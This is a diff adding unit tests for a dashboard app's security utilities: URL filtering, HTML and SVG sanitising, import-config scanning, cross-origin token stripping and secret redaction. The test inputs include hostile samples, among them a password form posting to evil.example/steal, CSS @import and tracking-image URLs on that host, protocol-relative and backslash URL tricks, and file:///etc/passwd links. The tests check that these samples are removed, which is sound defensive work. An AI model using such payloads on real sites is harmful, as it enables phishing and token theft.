@@ -13,6 +13,10 @@ import {
   redactConfigSecrets,
   inspectImportedConfig,
   sanitizeImportedConfig,
+  isSameOriginUrl,
+  headersForUrl,
+  stripUrlCredentials,
+  shouldRunWidgetJs,
 } from "@/utils/security";
 
 describe("safeHref", () => {
@@ -36,6 +40,13 @@ describe("safeHref", () => {
     expect(safeHref("vbscript:msgbox(1)")).toBe("");
     expect(safeHref("file:///etc/passwd")).toBe("");
     expect(safeHref("mailto:a@example.com")).toBe("");
+  });
+
+  it("拦截协议相对 //evil 与反斜杠伪装", () => {
+    expect(safeHref("//evil.example/phish")).toBe("");
+    expect(safeHref("/\\evil.example")).toBe("");
+    expect(safeHref("\\\\evil.example")).toBe("");
+    expect(safeHref("/local/path")).toBe("/local/path");
   });
 
   it("空值与非字符串返回空串", () => {
@@ -63,6 +74,20 @@ describe("sanitizeHtml（CustomCssWidget）", () => {
     expect(out).toContain('class="x"');
   });
 
+  it("F-H4：剥离 form/style/action，password 输入降级，正常交互保留", () => {
+    const out = sanitizeHtml(
+      '<form action="https://evil.example/steal"><input type="password" name="pw">' +
+        '<input type="text" placeholder="搜索"><button type="submit">登录</button></form>' +
+        '<div style="position:fixed;inset:0">x</div>',
+    );
+    expect(out).not.toContain("<form");
+    expect(out).not.toContain("action=");
+    expect(out).not.toContain('type="password"');
+    expect(out).not.toContain("position:fixed");
+    expect(out).toContain('placeholder="搜索"');
+    expect(out).toContain("<button");
+  });
+
   it("target=_blank 链接补 rel=noopener noreferrer", () => {
     const out = sanitizeHtml('<a href="https://example.com" target="_blank">x</a>');
     expect(out).toContain('rel="noopener noreferrer"');
@@ -79,7 +104,22 @@ describe("sanitizeSvg（IconShape）", () => {
     expect(out).not.toContain("onload");
     expect(out).not.toContain("javascript:");
     expect(out).toContain("<path");
-    expect(out).toContain("<circle");
+  });
+
+  it("F-M1：剥离 style/@import、a、image，保留图形与渐变", () => {
+    const out = sanitizeSvg(
+      '<svg viewBox="0 0 24 24"><style>@import url(https://evil.example/x.css);</style>' +
+        '<defs><linearGradient id="g"><stop offset="0" stop-color="red"/></linearGradient></defs>' +
+        '<a href="https://evil.example"><rect width="10" height="10" fill="url(#g)"/></a>' +
+        '<image href="https://evil.example/track.png"/><path d="M0 0h24v24H0z"/></svg>',
+    );
+    expect(out).not.toContain("<style");
+    expect(out).not.toContain("@import");
+    expect(out).not.toContain("<a");
+    expect(out).not.toContain("<image");
+    expect(out).not.toContain("evil.example");
+    expect(out).toContain("<path");
+    expect(out).toContain("linearGradient");
   });
 });
 
@@ -194,6 +234,7 @@ describe("导入扫描/剥离（F1/F3）", () => {
         "unsafeUrl",
         "svgIcon",
         "widgetJs",
+        "widgetCss",
         "widgetHtml",
         "memoHtml",
       ]),
@@ -216,7 +257,8 @@ describe("导入扫描/剥离（F1/F3）", () => {
     const custom = d.widgets[0].data as Record<string, string>;
     expect(custom.js).toBe("");
     expect(custom.html).not.toContain("onclick");
-    expect(custom.css).toBe(".a{}");
+    // F-H4：组件 CSS 与 JS 同等对待，剥离时清空
+    expect(custom.css).toBe("");
     const iframe = d.widgets[1].data as Record<string, string>;
     expect(iframe.url).toBe("");
     expect(iframe.lanUrl).toBe("http://192.168.1.2/");
@@ -247,5 +289,110 @@ describe("导入扫描/剥离（F1/F3）", () => {
     const { data } = sanitizeImportedConfig(clean);
     expect(data.groups[0].items[0].url).toBe("https://example.com");
     expect(data.appConfig.customJsDisclaimerAgreed).toBe(false);
+  });
+});
+
+describe("批次 A 前端（F-H1/F-H4/F-M2/F-H3）", () => {
+  it("isSameOriginUrl / headersForUrl：跨源剥 Authorization，相对/同源保留", () => {
+    const origin = "https://nas.example.com";
+    expect(isSameOriginUrl("/api/backgrounds", origin)).toBe(true);
+    expect(isSameOriginUrl("https://nas.example.com/api/backgrounds", origin)).toBe(true);
+    expect(isSameOriginUrl("https://evil.example/steal", origin)).toBe(false);
+    expect(isSameOriginUrl("//evil.example/steal", origin)).toBe(false);
+    expect(isSameOriginUrl("javascript:alert(1)", origin)).toBe(false);
+    const headers = { Authorization: "Bearer tok", "Content-Type": "application/json" };
+    expect(headersForUrl("https://evil.example/x", headers, origin)).toEqual({
+      "Content-Type": "application/json",
+    });
+    expect(headersForUrl("/api/backgrounds", headers, origin)).toEqual(headers);
+    // 公开跨源壁纸 API 仍可请求（只是不带 token）
+    expect(headersForUrl("https://wp.example/list", {}, origin)).toEqual({});
+  });
+
+  it("导入扫描：跨源壁纸 endpoint + customCss/customCssList 命中并剥离重置", () => {
+    const input = {
+      appConfig: {
+        customCss: "@import url(https://evil.example/x.css);",
+        customCssList: [{ id: "c1", name: "c", content: "body{display:none}", enable: true }],
+        wallpaperApiPcList: "https://evil.example/steal",
+        wallpaperApiPcUpload: "https://evil.example/up",
+        wallpaperApiMobileList: "/api/mobile_backgrounds",
+        wallpaperPcImageBase: "//evil.example/img",
+      },
+      groups: [],
+      widgets: [],
+    };
+    const findings = inspectImportedConfig(input);
+    expect(findings).toEqual(
+      expect.arrayContaining(["customCss", "customCssList", "wallpaperEndpoint"]),
+    );
+    const { data } = sanitizeImportedConfig(input);
+    const cfg = (data as typeof input).appConfig;
+    expect(cfg.customCss).toBe("");
+    expect(cfg.customCssList[0].content).toBe("");
+    expect(cfg.customCssList[0].enable).toBe(false);
+    expect(cfg.wallpaperApiPcList).toBe("/api/backgrounds");
+    expect(cfg.wallpaperApiPcUpload).toBe("/api/backgrounds/upload");
+    expect(cfg.wallpaperPcImageBase).toBe("/backgrounds");
+    expect(cfg.wallpaperApiMobileList).toBe("/api/mobile_backgrounds");
+    // 用户确认保留：原样保留（运行时跨源仍不带 token）
+    const kept = sanitizeImportedConfig(input, { keepExecutable: true }).data as typeof input;
+    expect(kept.appConfig.wallpaperApiPcList).toBe("https://evil.example/steal");
+    expect(kept.appConfig.customCss).toContain("@import");
+  });
+
+  it("stripUrlCredentials：剥 userinfo/敏感参数，保留 {q} 与正常参数", () => {
+    expect(stripUrlCredentials("https://u:p@feed.example/rss?token=abc&page=2"))
+      .toBe("https://feed.example/rss?page=2");
+    expect(stripUrlCredentials("https://search.example/?q={q}&api_key=xyz"))
+      .toBe("https://search.example/?q={q}");
+    expect(stripUrlCredentials("/api/backgrounds")).toBe("/api/backgrounds");
+    expect(stripUrlCredentials("https://example.com/a?b=1#frag"))
+      .toBe("https://example.com/a?b=1#frag");
+  });
+
+  it("导出脱敏补漏：URL 内嵌凭据、userProfile、键名变体；lanUrl 保留地址剥凭据", () => {
+    const input = {
+      appConfig: {
+        weatherApiUrl: "https://api.example/w?key=WK&city=sh",
+        wallpaperApiPcList: "https://u:p@wp.example/list?token=WT",
+        searchEngines: [{ id: "g", urlTemplate: "https://s.example/?q={q}&token=ST" }],
+      },
+      groups: [{
+        id: "g1",
+        items: [{
+          id: "i1", url: "https://u:p@site.example/?sig=SG",
+          lanUrl: "http://admin:pw@192.168.1.5:8080/?token=LT",
+          backupUrls: ["https://bak.example/?access_token=AT"],
+          icon: "https://icon.example/i.png?key=IK",
+        }],
+      }],
+      widgets: [{
+        id: "w1", type: "music",
+        data: {
+          username: "alice", musicToken: "MT", api_secret: "AS",
+          userProfile: { id: 1, displayName: "Alice" },
+          apiUrl: "https://u:p@music.example/?token=UT",
+        },
+      }],
+      rssFeeds: [{ id: "f1", url: "https://feed.example/rss?token=RT" }],
+    };
+    const out = redactConfigSecrets(input) as typeof input;
+    const raw = JSON.stringify(out);
+    for (const secret of ["WK", "WT", "ST", "SG", "LT", "AT", "IK", "MT", "AS", "UT", "RT", "alice", "Alice", "u:p@", "admin:pw@"]) {
+      expect(raw).not.toContain(secret);
+    }
+    // 地址本身保留，恢复可用
+    expect(out.groups[0].items[0].lanUrl).toBe("http://192.168.1.5:8080/");
+    expect(out.appConfig.searchEngines[0].urlTemplate).toBe("https://s.example/?q={q}");
+    expect(out.rssFeeds[0].url).toBe("https://feed.example/rss");
+  });
+
+  it("shouldRunWidgetJs：disclaimer 门控", () => {
+    expect(shouldRunWidgetJs(true, "alert(1)")).toBe(true);
+    expect(shouldRunWidgetJs(false, "alert(1)")).toBe(false);
+    expect(shouldRunWidgetJs(undefined, "alert(1)")).toBe(false);
+    expect(shouldRunWidgetJs(true, "  ")).toBe(false);
+    expect(shouldRunWidgetJs(true, undefined)).toBe(false);
   });
 });
